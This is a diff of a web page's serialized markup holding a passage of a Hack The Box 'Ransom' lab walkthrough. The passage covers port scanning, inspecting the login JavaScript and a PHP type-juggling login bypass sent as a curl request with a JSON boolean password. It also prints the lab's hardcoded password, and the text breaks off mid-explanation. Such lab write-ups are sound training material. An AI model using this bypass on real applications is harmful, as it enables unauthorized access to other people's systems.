@@ -1,34 +1,34 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
-1b:"ViewportBoundary"
-1c:I[484,[],"$1b"]
-1d:"MetadataBoundary"
-1e:I[484,[],"$1d"]
-1f:"$Sreact.suspense"
+f:I[7549,["756","$b","851","$c"],"$e"]
+1a:"ViewportBoundary"
+1b:I[484,[],"$1a"]
+1c:"MetadataBoundary"
+1d:I[484,[],"$1c"]
+1e:"$Sreact.suspense"
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Ransom Walkthrough"}],["$","p",null,{"className":"article-dek","children":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded application password in source also authenticated as root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Ransom"}],["$","small",null,{"children":"Linux · Medium"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:00:34.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],["$","a",null,{"href":"https://www.hackthebox.com/machines/ransom","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ","$L10","$L11"]}]]}]],null,null]}]]}],"$L12"]}],"$L13","$L14"]}],"$L15"]}],"$L16","$L17"],["$L18"],"$L19"]}],"p":"$@1a","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Ransom Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded application password in source also authenticated as root."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Ransom"}],["$","small",null,{"children":["Linux"," · ","Medium"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:00:34.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-ransom-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1c",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1e",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1f",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Ransom Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Ransom Walkthrough"}],["$","meta","13",{"property":"og:description","content":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Ransom Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:00:34.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:00:34.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Ransom Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Ransom Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}],"$L20","$L21","$L22","$L23","$L24"]}]}],null]}],null]}],"p":"$@25","v":null,"s":"$7"}},"a":"$@26","u":"$@27","b":"ddC_RcSmY2laJBHPkFOkc"}
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Ransom Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"noindex, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Ransom Walkthrough"}],["$","meta","13",{"property":"og:description","content":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Ransom Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:00:34.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:00:34.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Ransom Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Ransom Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"16x16 32x32 48x48"}],"$L1f","$L20","$L21","$L22","$L23"]}]}],null]}],null]}],"p":"$@24","v":null,"s":"$7"}},"a":"$@25","u":"$@26","b":"NKzrcSzNK4fmrwwktyfg-"}
+27:I[1869,["756","$b","851","$c"],"Optional"]
 28:"ArticleReadingGuide"
-29:I[8945,["500","$b","851","$c"],"$28"]
+29:I[8725,["756","$b","851","$c"],"$28"]
 2c:I[484,[],"OutletBoundary"]
 2e:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-ransom-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
-10:["$","span",null,{"aria-hidden":"true","children":"↗"}]
-11:["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]
-12:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-ransom-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Ransom machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Ransom machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/ransom","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
-13:["$","div",null,{"className":"article-rule"}]
-2a:T4db2,<p><strong>Difficulty:</strong> Medium<br><strong>OS:</strong> Linux<br><strong>IP:</strong> 10.129.227.93<br><strong>Attacker IP:</strong> 10.10.16.84  </p>
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
+10:["$","a",null,{"href":"https://www.hackthebox.com/machines/ransom","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
+11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-ransom-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Ransom machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Ransom machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/ransom","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
+12:["$","div",null,{"className":"article-rule"}]
+2a:T5a22,<p><strong>Difficulty:</strong> Medium<br><strong>OS:</strong> Linux<br><strong>IP:</strong> 10.129.227.93<br><strong>Attacker IP:</strong> 10.10.16.84  </p>
 <hr>
 
 
@@ -40,41 +40,41 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 </blockquote>
 <p>The methodology here is:</p>
 <ol>
-<li><strong>Enumerate</strong> : find every door and window before trying to open one</li>
-<li><strong>Understand</strong> : know what tech stack you're dealing with before attacking it</li>
-<li><strong>Exploit</strong> : use the smallest, most precise attack that works</li>
-<li><strong>Escalate</strong> : once inside, treat the system like a puzzle; what was left behind?</li>
+<li><strong>Enumerate</strong>: find every door and window before trying to open one</li>
+<li><strong>Understand</strong>: know what tech stack you're dealing with before attacking it</li>
+<li><strong>Exploit</strong>: use the smallest, most precise attack that works</li>
+<li><strong>Escalate</strong>: once inside, treat the system like a puzzle; what was left behind?</li>
 </ol>
 <p>Every step below follows this loop.</p>
 <hr>
 <h2 id="step-1-port-scanning">Step 1: Port Scanning</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.227.93
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.227.93
 </code></pre>
 
 <p>Before anything else, we need to know what services are <strong>listening for connections</strong>. A port is a numbered door on a machine. Open ports = potential entry points.</p>
 <ul>
-<li><code>-p-</code> means scan <strong>all 65535 ports</strong>, not just the common top 1000. Defenders sometimes hide services on unusual ports. We Do not assume only standard ports are in use.</li>
-<li><code>--min-rate 10000</code> speeds the scan up significantly. On HTB, speed is fine - in real engagements you'd slow down to avoid detection.</li>
+<li><code class="article-code-short">-p-</code> means scan <strong>all 65535 ports</strong>, not just the common top 1000. Defenders sometimes hide services on unusual ports. We never assume only standard ports are in use.</li>
+<li><code><span class="whole-word">--min</span>-rate 10000</code> speeds the scan up significantly. On HTB, speed is fine - in real engagements you'd slow down to avoid detection.</li>
 </ul>
 
 
 
 
-<pre tabindex="0" aria-label="Code or terminal block 2"><code>22/tcp open  ssh
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 2"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp open  ssh
 80/tcp open  http
 </code></pre>
 <p>Two ports. Small attack surface. Both are standard - SSH for remote shell access and HTTP for a web application. The web app is almost always the primary entry point on HTB boxes.</p>
 <hr>
 <h2 id="step-2-service-enumeration">Step 2: Service Enumeration</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">nmap -p 22,80 -sCV 10.129.227.93
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p 22,80 -sCV 10.129.227.93
 </code></pre>
 
 <p>Now we know the doors exist. We need to know <strong>what's behind each door</strong>. This scan:</p>
 <ul>
-<li><code>-sC</code> runs default scripts - they probe each service and pull useful info automatically</li>
-<li><code>-sV</code> detects the exact software version running</li>
+<li><code class="article-code-short">-sC</code> runs default scripts - they probe each service and pull useful info automatically</li>
+<li><code class="article-code-short">-sV</code> detects the exact software version running</li>
 </ul>
 <p>Version information is critical because:</p>
 <ul>
@@ -83,14 +83,14 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <li>Framework versions affect what vulnerabilities exist</li>
 </ul>
 
-<pre tabindex="0" aria-label="Code or terminal block 4"><code>22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.4
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 4"><span class="article-code-toolbar" data-language="text"></span><code>22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.4
 80/tcp open  http    Apache httpd 2.4.41
                      Redirected to http://10.129.227.93/login
 </code></pre>
 <p>Key observations:</p>
 <ul>
 <li>SSH is OpenSSH 8.2p1 - no known exploitable CVEs, so we park this for now</li>
-<li>The web server redirects to <code>/login</code> : there's a login page we need to deal with</li>
+<li>The web server redirects to <code class="article-code-short">/login</code>: there's a login page we need to deal with</li>
 <li>Apache 2.4.41 + Ubuntu 20.04 focal - this helps if we need to match exploits later</li>
 </ul>
 
@@ -100,12 +100,12 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <h2 id="step-3-web-reconnaissance">Step 3: Web Reconnaissance</h2>
 
 <p>Visit <code>http://10.129.227.93</code> in a browser (or curl). Observe the login page. View page source.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 5"><code class="language-bash" data-language="bash">curl -s http://10.129.227.93/login | grep -A 30 '&lt;script&gt;'
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 5"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s http://10.129.227.93/login | grep -A 30 '&lt;script&gt;'
 </code></pre>
 
 <p>When you see a login page, don't immediately start guessing passwords. <strong>Read the code first</strong>. Modern web apps handle login through JavaScript - understanding how the JS works tells you exactly what request is being made, to which endpoint, with what parameters.</p>
 <p>From the page source, the relevant JavaScript is:</p>
-<pre tabindex="0" aria-label="javascript code or terminal block 6"><code class="language-javascript" data-language="javascript">$('#loginform').submit(function() {
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 6"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">$('#loginform').submit(function() {
     $.ajax({
         type: "GET",
         url: 'api/login',
@@ -122,7 +122,7 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 </code></pre>
 <h3 id="what-this-tells-us">What this tells us</h3>
 <ol>
-<li>Login is a <strong>GET request</strong> to <code>/api/login</code> : unusual. Normally logins are POST.</li>
+<li>Login is a <strong>GET request</strong> to <code>/api/login</code>: unusual. Normally logins are POST.</li>
 <li>The password is sent as a <strong>URL query parameter</strong>: <code>/api/login?password=...</code></li>
 <li>The server responds with the string <code>"Login Successful"</code> or <code>"Invalid Login"</code></li>
 </ol>
@@ -130,33 +130,33 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <p>"The login is using GET - that's already weird. Passwords in GET requests get logged everywhere. What else is non-standard here? What if I change the data format?"</p>
 
 <p>We also identify the tech stack:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 7"><code class="language-bash" data-language="bash">curl -I http://10.129.227.93
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 7"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -I http://10.129.227.93
 </code></pre>
 <p>Response headers show <code>laravel_session</code> cookies → this is a <strong>Laravel</strong> (PHP framework) application. This is critical because Laravel has specific behaviors around how it parses request bodies.</p>
 <hr>
 <h2 id="step-4-login-bypass-php-type-juggling">Step 4: Login Bypass (PHP Type Juggling)</h2>
 <h3 id="the-vulnerability">The Vulnerability</h3>
-<p>Laravel (and PHP in general) can parse JSON bodies even on GET requests if the <code>Content-Type: application/json</code> header is present. More importantly, PHP's loose comparison operator <code>==</code> has a dangerous property:</p>
-<pre tabindex="0" aria-label="php code or terminal block 8"><code class="language-php" data-language="php">true == "any string at all"  // evaluates to TRUE
+<p>Laravel (and PHP in general) can parse JSON bodies even on GET requests if the <code>Content-Type: application/json</code> header is present. More importantly, PHP's loose comparison operator <code class="article-code-short">==</code> has a dangerous property:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 8"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">true == "any string at all"  // evaluates to TRUE
 </code></pre>
-<p>This is called <strong>type juggling</strong>. When PHP compares a boolean <code>true</code> to any non-empty string using <code>==</code>, the string gets converted to boolean <code>true</code>, and <code>true == true</code> is always true.</p>
+<p>This is called <strong>type juggling</strong>. When PHP compares a boolean <code class="article-code-short">true</code> to any non-empty string using <code class="article-code-short">==</code>, the string gets converted to boolean <code class="article-code-short">true</code>, and <code>true == true</code> is always true.</p>
 <p>The server-side code (as we'll confirm later) looks like:</p>
-<pre tabindex="0" aria-label="php code or terminal block 9"><code class="language-php" data-language="php">if ($request-&gt;get('password') == "UHC-March-Global-PW!") {
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 9"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">if ($request-&gt;get('password') == "UHC-March-Global-PW!") {
     return "Login Successful";
 }
 </code></pre>
-<p>If we send <code>{"password": true}</code> as JSON, PHP receives the boolean <code>true</code>, and <code>true == "UHC-March-Global-PW!"</code> evaluates to <code>true</code> - login bypassed.</p>
+<p>If we send <code>{"password": true}</code> as JSON, PHP receives the boolean <code class="article-code-short">true</code>, and <code>true == "UHC-March-Global-PW!"</code> evaluates to <code class="article-code-short">true</code> - login bypassed.</p>
 
-<pre tabindex="0" aria-label="bash code or terminal block 10"><code class="language-bash" data-language="bash">curl -s -X GET http://10.129.227.93/api/login \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 10"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -s -X GET http://10.129.227.93/api/login \
   -H 'Content-Type: application/json' \
   -d '{"password": true}'
 </code></pre>
 <h3 id="mechanism-step-by-step">Mechanism step by step</h3>
 <ol>
 <li>We send a <strong>GET request</strong> (matching the only allowed method)</li>
-<li>We set <code>Content-Type: application/json</code> : this tells Laravel to parse the body as JSON</li>
-<li>Laravel's request object reads <code>password</code> from the JSON body</li>
-<li>PHP compares: <code>true == "UHC-March-Global-PW!"</code> → <code>true</code></li>
